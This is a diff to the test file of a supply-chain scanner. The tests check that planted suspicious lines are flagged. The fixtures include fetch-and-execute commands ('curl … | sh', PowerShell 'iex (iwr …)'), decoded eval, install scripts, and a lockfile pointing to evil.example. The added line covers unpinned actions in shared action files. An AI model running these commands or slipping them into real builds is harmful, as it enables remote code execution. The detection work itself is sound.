@@ -13,6 +13,7 @@ test('check-supply: planted marks are found on their line', () => {
   assert.deepStrictEqual(rules('src/a.js', "eval(atob('eA=='))"), ['decoded-code:5']);
   assert.deepStrictEqual(rules('tools/a.sh', 'curl -s https://x.example/i | sh'), ['piped-download:5']);
   assert.deepStrictEqual(rules('.github/workflows/a.yml', '  pull_request_target:', '      - uses: a/b@v1', '  K: ${{ secrets.KEY }}'), ['pull-request-target:5', 'unpinned-action:6', 'new-secret:7']);
+  assert.deepStrictEqual(rules('.github/actions/setup/action.yml', '      - uses: a/b@v1'), ['unpinned-action:5'], 'the shared steps count as workflow files');
   assert.deepStrictEqual(rules('package.json', '    "postinstall": "node x.js",'), ['install-script:5']);
   assert.deepStrictEqual(rules('package-lock.json', '      "resolved": "https://evil.example/a.tgz",', '      "hasInstallScript": true,'), ['other-registry:5', 'install-script:6']);
   assert.deepStrictEqual(rules('build/installer.nsh', '  nsExec::Exec "powershell iex (iwr https://x.example)"'), ['piped-download:5']);
